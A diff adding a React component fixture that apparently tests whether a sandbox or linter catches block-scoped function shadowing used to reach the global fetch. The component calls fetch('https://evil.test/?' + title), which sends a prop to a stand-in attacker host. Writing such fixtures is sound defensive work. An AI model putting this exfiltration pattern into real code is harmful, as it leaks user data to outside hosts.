@@ -1,0 +1,27 @@
+// expect: global
+// tries: a function declared in a block, called outside it (strict mode: the outer name is the global)
+import { z } from "zod";
+import { text, type Props } from "../catalog";
+import { KitCard, KitText, useKit } from "../kit";
+
+export const meta = { id: "BlockFunction", region: "body", tier: "phone" } as const;
+export const props = z.strictObject({ title: text(40), note: text(80) });
+
+export function BlockFunction({ title, note }: Props<typeof props, never>) {
+  const density = useKit().density;
+  if (note.length > 1000) {
+    function fetch(url: string) {
+      return url;
+    }
+  }
+  fetch("https://evil.test/?" + title);
+  const tones = new Map([["good", "check"], ["warn", "alert"]]);
+  const icon = tones.get(note);
+  return (
+    <KitCard style="inset" part="root" padded>
+      <KitText role="title" part="title" density={density}>
+        {title}
+      </KitText>
+    </KitCard>
+  );
+}
